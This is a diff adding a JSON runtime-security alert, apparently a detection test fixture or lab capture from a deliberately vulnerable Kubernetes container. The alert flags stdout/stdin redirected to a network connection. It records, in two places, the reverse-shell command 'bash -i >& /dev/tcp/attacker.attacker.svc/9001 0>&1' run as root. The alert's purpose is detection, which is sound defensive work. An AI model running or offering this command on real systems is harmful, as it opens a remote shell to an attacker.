@@ -1,0 +1,43 @@
+{
+  "hostname": "hpvictus15",
+  "output": "10:39:09.960627025: Notice Redirect stdout/stdin to network connection | gparent=<NA> ggparent=<NA> gggparent=<NA> fd.sip=10.43.29.75 connection=10.42.0.32:52740->10.43.29.75:9001 lport=52740 rport=9001 fd_type=ipv4 fd_proto=tcp evt_type=dup2 user=root user_uid=0 user_loginuid=-1 process=bash proc_exepath=/usr/bin/bash parent=<NA> command=bash -c bash -i >& /dev/tcp/attacker.attacker.svc/9001 0>&1 & terminal=0 container_id=7aab4278ede4 container_name=app container_image_repository=docker.io/kestrel/vulnerable-app container_image_tag=0.1.0 k8s_pod_name=vulnerable-app-5686876b9f-s6ltm k8s_ns_name=vuln-app",
+  "output_fields": {
+    "container.id": "7aab4278ede4",
+    "container.image.repository": "docker.io/kestrel/vulnerable-app",
+    "container.image.tag": "0.1.0",
+    "container.name": "app",
+    "evt.time": 1795257549960627025,
+    "evt.type": "dup2",
+    "fd.l4proto": "tcp",
+    "fd.lport": 52740,
+    "fd.name": "10.42.0.32:52740->10.43.29.75:9001",
+    "fd.rport": 9001,
+    "fd.sip": "10.43.29.75",
+    "fd.type": "ipv4",
+    "k8s.ns.name": "vuln-app",
+    "k8s.pod.name": "vulnerable-app-5686876b9f-s6ltm",
+    "proc.aname[2]": null,
+    "proc.aname[3]": null,
+    "proc.aname[4]": null,
+    "proc.cmdline": "bash -c bash -i >& /dev/tcp/attacker.attacker.svc/9001 0>&1 &",
+    "proc.exepath": "/usr/bin/bash",
+    "proc.name": "bash",
+    "proc.pname": "<NA>",
+    "proc.tty": 0,
+    "user.loginuid": -1,
+    "user.name": "root",
+    "user.uid": 0
+  },
+  "priority": "Notice",
+  "rule": "Redirect STDOUT/STDIN to Network Connection in Container",
+  "source": "syscall",
+  "tags": [
+    "T1059",
+    "container",
+    "maturity_stable",
+    "mitre_execution",
+    "network",
+    "process"
+  ],
+  "time": "2026-11-21T10:39:09.960627025Z"
+}
